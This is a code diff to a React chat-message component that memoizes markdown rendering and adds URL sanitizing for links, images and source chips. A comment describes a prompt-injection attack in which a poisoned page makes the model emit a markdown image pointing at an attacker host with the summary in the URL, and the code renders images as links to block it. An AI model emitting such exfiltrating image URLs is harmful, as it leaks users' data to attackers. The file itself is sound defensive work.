@@ -1,8 +1,8 @@
-import React, { useMemo, useState } from 'react';
+import React, { memo, useMemo, useState } from 'react';
+import type { Components } from 'react-markdown';
 import ReactMarkdown from 'react-markdown';
 import remarkGfm from 'remark-gfm';
-import rehypeHighlight from 'rehype-highlight';
-import { AnimatePresence, motion } from 'motion/react';
+import { AnimatePresence, m } from 'motion/react';
 import {
   Check,
   Copy,
@@ -18,12 +18,13 @@ import {
   Info,
 } from 'lucide-react';
 import type { ChatMessage, PageParagraph } from '../types';
-import { extractDomain } from '../lib/webSearch';
+import { extractDomain, sanitizeHttpUrl } from '../lib/webSearchRouting';
+import { rehypeLiteHighlight } from '../lib/rehypeLiteHighlight';
 import { extractFollowUps } from '../lib/prompts';
 import {
   hasIntelligentUIBlocks,
-  messageToCleanMarkdown,
   parseMessageSegments,
+  segmentsToCleanMarkdown,
 } from '../lib/iui';
 import { EASE_FUNCTIONAL, LIST_ITEM_VARIANTS, POPOVER_VARIANTS } from '../lib/motion';
 import { localizePromptNameById, useI18n } from '../lib/i18n';
@@ -239,18 +240,113 @@ function CodeBlock({
   );
 }
 
-const REHYPE_PLUGINS = [
-  [
-    rehypeHighlight,
-    {
-      detect: true,
-      ignoreMissing: true,
-      plainText: ['txt', 'text', 'plaintext', 'plain'],
-    },
-  ] as [typeof rehypeHighlight, Record<string, unknown>],
-];
+const REHYPE_PLUGINS = [rehypeLiteHighlight];
+const REMARK_PLUGINS = [remarkGfm];
 
-export function StreamingMessage({
+function isOverviewHeading(children: React.ReactNode): boolean {
+  return /^(概述|总览|导语|核心结论|overview|tl;?dr)$/i.test(extractTextContent(children).trim());
+}
+
+interface MarkdownSegmentProps {
+  md: string;
+  paragraphMap: Map<number, PageParagraph>;
+  onCiteClick: (index: number, snippet?: string) => void;
+  onCopy: (text: string) => void;
+  isZh: boolean;
+  isVideo?: boolean;
+  onSeekVideo?: (seconds: number) => void;
+}
+
+/**
+ * Memoized markdown renderer: `components` stays referentially stable so react-markdown does not
+ * remount every subtree per token, and unchanged (already finished) segments skip re-parsing entirely.
+ */
+const MarkdownSegment = memo(function MarkdownSegment({
+  md,
+  paragraphMap,
+  onCiteClick,
+  onCopy,
+  isZh,
+  isVideo,
+  onSeekVideo,
+}: MarkdownSegmentProps) {
+  const components = useMemo<Components>(
+    () => ({
+      pre: ({ children }) => <CodeBlock onCopy={onCopy}>{children}</CodeBlock>,
+      table: ({ children }) => (
+        <div className="overflow-x-auto my-2">
+          <table>{children}</table>
+        </div>
+      ),
+      h2: ({ children }) => (
+        <h2 data-overview-heading={isOverviewHeading(children) ? 'true' : undefined}>{children}</h2>
+      ),
+      h3: ({ children }) => (
+        <h3 data-overview-heading={isOverviewHeading(children) ? 'true' : undefined}>{children}</h3>
+      ),
+      h4: ({ children }) => (
+        <h4 data-overview-heading={isOverviewHeading(children) ? 'true' : undefined}>{children}</h4>
+      ),
+      p: ({ children }) => (
+        <p>{injectCitations(children, paragraphMap, onCiteClick, isZh, isVideo, onSeekVideo)}</p>
+      ),
+      li: ({ children }) => (
+        <li>{injectCitations(children, paragraphMap, onCiteClick, isZh, isVideo, onSeekVideo)}</li>
+      ),
+      blockquote: ({ children }) => (
+        <blockquote>
+          {injectCitations(children, paragraphMap, onCiteClick, isZh, isVideo, onSeekVideo)}
+        </blockquote>
+      ),
+      a: ({ href, children }) => {
+        const safeHref = sanitizeHttpUrl(href);
+        if (!safeHref) {
+          return <span>{children}</span>;
+        }
+        return (
+          <a
+            href={safeHref}
+            target="_blank"
+            rel="noopener noreferrer"
+            className="underline decoration-dotted underline-offset-2 hover:opacity-80"
+            style={{ color: 'var(--cite-fg)' }}
+          >
+            {children}
+          </a>
+        );
+      },
+      // Never auto-load remote images from model output: a prompt-injected page could make the model
+      // emit ![](https://attacker/?d=<summary>) and exfiltrate data with zero clicks. Render a link instead.
+      img: ({ src, alt }) => {
+        const safeSrc = sanitizeHttpUrl(typeof src === 'string' ? src : undefined);
+        const label = alt?.trim() || (safeSrc ? extractDomain(safeSrc) : '') || (isZh ? '图片' : 'image');
+        if (!safeSrc) return <span>{label}</span>;
+        return (
+          <a
+            href={safeSrc}
+            target="_blank"
+            rel="noopener noreferrer"
+            className="underline decoration-dotted underline-offset-2 hover:opacity-80"
+            style={{ color: 'var(--cite-fg)' }}
+          >
+            {isZh ? `[图片] ${label}` : `[Image] ${label}`}
+          </a>
+        );
+      },
+    }),
+    [paragraphMap, onCiteClick, onCopy, isZh, isVideo, onSeekVideo],
+  );
+
+  return (
+    <div className="zephyr-md">
+      <ReactMarkdown remarkPlugins={REMARK_PLUGINS} rehypePlugins={REHYPE_PLUGINS} components={components}>
+        {md}
+      </ReactMarkdown>
+    </div>
+  );
+});
+
+export const StreamingMessage = memo(function StreamingMessage({
   message,
   isFirstMessage = false,
   isVideo = false,
@@ -266,7 +362,9 @@ export function StreamingMessage({
   const [copied, setCopied] = useState(false);
   const [showPlainText, setShowPlainText] = useState(false);
   const [expandWebSources, setExpandWebSources] = useState(false);
-  const [showTelemetry, setShowTelemetry] = useState(false);
+  const [telemetryHover, setTelemetryHover] = useState(false);
+  const [telemetryPinned, setTelemetryPinned] = useState(false);
+  const showTelemetry = telemetryHover || telemetryPinned;
 
   const paragraphMap = useMemo(() => {
     const map = new Map<number, PageParagraph>();
@@ -287,9 +385,10 @@ export function StreamingMessage({
     [message.role, cleanText],
   );
   const hasIUI = useMemo(() => hasIntelligentUIBlocks(segments), [segments]);
+  // Plain-markdown export is only needed for the plain view / copy; avoid re-deriving it per token
   const plainMarkdown = useMemo(
-    () => (hasIUI ? messageToCleanMarkdown(cleanText) : cleanText),
-    [hasIUI, cleanText],
+    () => (hasIUI && showPlainText ? segmentsToCleanMarkdown(segments) : cleanText),
+    [hasIUI, showPlainText, segments, cleanText],
   );
 
   if (message.hidden) {
@@ -313,7 +412,7 @@ export function StreamingMessage({
       : undefined;
 
     return (
-      <motion.div
+      <m.div
         variants={LIST_ITEM_VARIANTS}
         initial="initial"
         animate="animate"
@@ -349,13 +448,13 @@ export function StreamingMessage({
           className="h-px flex-1"
           style={{ backgroundColor: 'var(--border-strong)' }}
         />
-      </motion.div>
+      </m.div>
     );
   }
 
   if (message.role === 'user') {
     return (
-      <motion.div
+      <m.div
         variants={LIST_ITEM_VARIANTS}
         initial="initial"
         animate="animate"
@@ -380,12 +479,16 @@ export function StreamingMessage({
               }}
             >
               <Sparkles strokeWidth={1.85} className="w-3 h-3" />
-              {message.displayPromptName}
+              {localizePromptNameById(
+                message.displayPromptId || 'custom',
+                message.displayPromptName,
+                locale,
+              )}
             </div>
           )}
           <div className="whitespace-pre-wrap break-words">{message.content}</div>
         </div>
-      </motion.div>
+      </m.div>
     );
   }
 
@@ -418,67 +521,26 @@ export function StreamingMessage({
   );
 
   const handleCopy = () => {
-    onCopy(plainMarkdown);
+    onCopy(hasIUI ? segmentsToCleanMarkdown(segments) : cleanText);
     setCopied(true);
     window.setTimeout(() => setCopied(false), 1600);
   };
 
-  const isOverviewHeading = (children: React.ReactNode): boolean =>
-    /^(概述|总览|导语|核心结论|overview|tl;?dr)$/i.test(extractTextContent(children).trim());
-
   const renderMarkdownBlock = (md: string, key: string) => (
-    <div key={key} className="zephyr-md">
-      <ReactMarkdown
-        remarkPlugins={[remarkGfm]}
-        rehypePlugins={REHYPE_PLUGINS}
-        components={{
-          pre: ({ children }) => <CodeBlock onCopy={onCopy}>{children}</CodeBlock>,
-          h2: ({ children }) => (
-            <h2 data-overview-heading={isOverviewHeading(children) ? 'true' : undefined}>
-              {children}
-            </h2>
-          ),
-          h3: ({ children }) => (
-            <h3 data-overview-heading={isOverviewHeading(children) ? 'true' : undefined}>
-              {children}
-            </h3>
-          ),
-          h4: ({ children }) => (
-            <h4 data-overview-heading={isOverviewHeading(children) ? 'true' : undefined}>
-              {children}
-            </h4>
-          ),
-          p: ({ children }) => (
-            <p>{injectCitations(children, paragraphMap, onCiteClick, isZh, isVideo, onSeekVideo)}</p>
-          ),
-          li: ({ children }) => (
-            <li>{injectCitations(children, paragraphMap, onCiteClick, isZh, isVideo, onSeekVideo)}</li>
-          ),
-          blockquote: ({ children }) => (
-            <blockquote>
-              {injectCitations(children, paragraphMap, onCiteClick, isZh, isVideo, onSeekVideo)}
-            </blockquote>
-          ),
-          a: ({ href, children }) => (
-            <a
-              href={href}
-              target="_blank"
-              rel="noreferrer"
-              className="underline decoration-dotted underline-offset-2 hover:opacity-80"
-              style={{ color: 'var(--cite-fg)' }}
-            >
-              {children}
-            </a>
-          ),
-        }}
-      >
-        {md}
-      </ReactMarkdown>
-    </div>
+    <MarkdownSegment
+      key={key}
+      md={md}
+      paragraphMap={paragraphMap}
+      onCiteClick={onCiteClick}
+      onCopy={onCopy}
+      isZh={isZh}
+      isVideo={isVideo}
+      onSeekVideo={onSeekVideo}
+    />
   );
 
   return (
-    <motion.div
+    <m.div
       variants={LIST_ITEM_VARIANTS}
       initial="initial"
       animate="animate"
@@ -519,11 +581,14 @@ export function StreamingMessage({
             {segments.map((seg, idx) =>
               seg.kind === 'markdown' ? (
                 renderMarkdownBlock(seg.content, `md-${idx}`)
+              ) : (seg.isClosed || !isStreaming) && seg.widgets.length === 0 ? (
+                // Unparseable / unknown block: fall back to showing the raw payload rather than dropping it
+                seg.raw.trim() ? renderMarkdownBlock(`\`\`\`json\n${seg.raw.trim()}\n\`\`\``, `iui-raw-${idx}`) : null
               ) : (
                 <IntelligentUIBlock
                   key={`iui-${idx}`}
                   widgets={seg.widgets}
-                  isClosed={seg.isClosed}
+                  isClosed={seg.isClosed || !isStreaming}
                   paragraphMap={paragraphMap}
                   onCiteClick={onCiteClick}
                   onSeekVideo={isVideo ? onSeekVideo : undefined}
@@ -546,6 +611,33 @@ export function StreamingMessage({
         >
           <AlertCircle className="w-4 h-4 shrink-0 mt-0.5" />
           <div className="min-w-0 flex-1 break-words">{message.error}</div>
+        </div>
+      )}
+
+      {message.status === 'done' && message.finishReason && (
+        <div
+          className="mt-1.5 flex items-center gap-1.5 text-[11.5px]"
+          style={{ color: 'var(--warning)' }}
+        >
+          <AlertCircle strokeWidth={1.85} className="w-3.5 h-3.5 shrink-0" />
+          <span>
+            {message.finishReason === 'length'
+              ? t('已达最大输出 Token 上限，回答被截断', 'Truncated: hit Max Output Tokens')
+              : message.finishReason === 'content_filter'
+                ? t('部分内容被安全策略过滤', 'Partially blocked by a safety filter')
+                : t('连接提前结束，回答可能不完整', 'Connection ended early; answer may be incomplete')}
+          </span>
+        </div>
+      )}
+
+      {message.notices && message.notices.length > 0 && (
+        <div className="mt-1.5 space-y-0.5 text-[11.5px]" style={{ color: 'var(--text-muted)' }}>
+          {message.notices.map((n) => (
+            <div key={n} className="flex items-start gap-1.5">
+              <Info strokeWidth={1.85} className="w-3.5 h-3.5 shrink-0 mt-px" />
+              <span>{n}</span>
+            </div>
+          ))}
         </div>
       )}
 
@@ -587,7 +679,7 @@ export function StreamingMessage({
 
           <AnimatePresence initial={false}>
             {expandWebSources && (
-              <motion.div
+              <m.div
                 key="web-sources-list"
                 initial={{ height: 0, opacity: 0 }}
                 animate={{
@@ -610,13 +702,15 @@ export function StreamingMessage({
               >
                 <div className="pt-2 flex flex-wrap gap-1.5">
                   {webSources.map((src, sIdx) => {
-                    const domain = src.siteName || extractDomain(src.url);
+                    const safeUrl = sanitizeHttpUrl(src.url);
+                    if (!safeUrl) return null;
+                    const domain = src.siteName || extractDomain(safeUrl);
                     return (
                       <a
-                        key={`${src.url}-${sIdx}`}
-                        href={src.url}
+                        key={`${safeUrl}-${sIdx}`}
+                        href={safeUrl}
                         target="_blank"
-                        rel="noreferrer"
+                        rel="noopener noreferrer"
                         title={src.snippet ? `${src.title}\n${src.snippet}` : src.title}
                         className="fm-pressable inline-flex items-center gap-1.5 max-w-full px-2 py-1 rounded-[7px] border text-[11.5px] hover:bg-[var(--bg-subtle)] transition-colors"
                         style={{
@@ -651,7 +745,7 @@ export function StreamingMessage({
                     );
                   })}
                 </div>
-              </motion.div>
+              </m.div>
             )}
           </AnimatePresence>
         </div>
@@ -713,15 +807,19 @@ export function StreamingMessage({
           {hasTelemetry && (
             <div
               className="relative shrink-0"
-              onMouseEnter={() => setShowTelemetry(true)}
-              onMouseLeave={() => setShowTelemetry(false)}
+              onMouseEnter={() => setTelemetryHover(true)}
+              onMouseLeave={() => setTelemetryHover(false)}
             >
               <button
                 type="button"
-                onClick={() => setShowTelemetry((v) => !v)}
-                onFocus={() => setShowTelemetry(true)}
-                onBlur={() => setShowTelemetry(false)}
+                onClick={() => setTelemetryPinned((v) => !v)}
+                onFocus={() => setTelemetryHover(true)}
+                onBlur={() => {
+                  setTelemetryHover(false);
+                  setTelemetryPinned(false);
+                }}
                 aria-label={t('查看调用统计', 'View generation stats')}
+                aria-expanded={showTelemetry}
                 className="fm-pressable inline-flex items-center justify-center w-7 h-7 rounded-[7px] hover:bg-[var(--bg-subtle)] hover:text-[var(--text-primary)] cursor-pointer transition-colors"
                 style={{
                   color: showTelemetry ? 'var(--text-primary)' : 'var(--text-muted)',
@@ -733,14 +831,14 @@ export function StreamingMessage({
 
               <AnimatePresence>
                 {showTelemetry && (
-                  <motion.div
+                  <m.div
                     key="telemetry-popover"
                     role="tooltip"
                     variants={POPOVER_VARIANTS}
                     initial="initial"
                     animate="animate"
                     exit="exit"
-                    className="origin-bottom-right absolute right-0 bottom-full mb-1.5 z-30 min-w-[204px] rounded-[10px] border px-3 py-2 text-[11.5px] space-y-1.5 pointer-events-none"
+                    className="origin-bottom-right absolute right-0 bottom-full mb-1.5 z-30 min-w-[204px] max-w-[calc(100vw-32px)] rounded-[10px] border px-3 py-2 text-[11.5px] space-y-1.5 pointer-events-none"
                     style={{
                       backgroundColor: 'var(--bg-surface)',
                       borderColor: 'var(--border-strong)',
@@ -804,13 +902,13 @@ export function StreamingMessage({
                       </span>
                     </div>
                   )}
-                  </motion.div>
+                  </m.div>
                 )}
               </AnimatePresence>
             </div>
           )}
         </div>
       )}
-    </motion.div>
+    </m.div>
   );
-}
+});
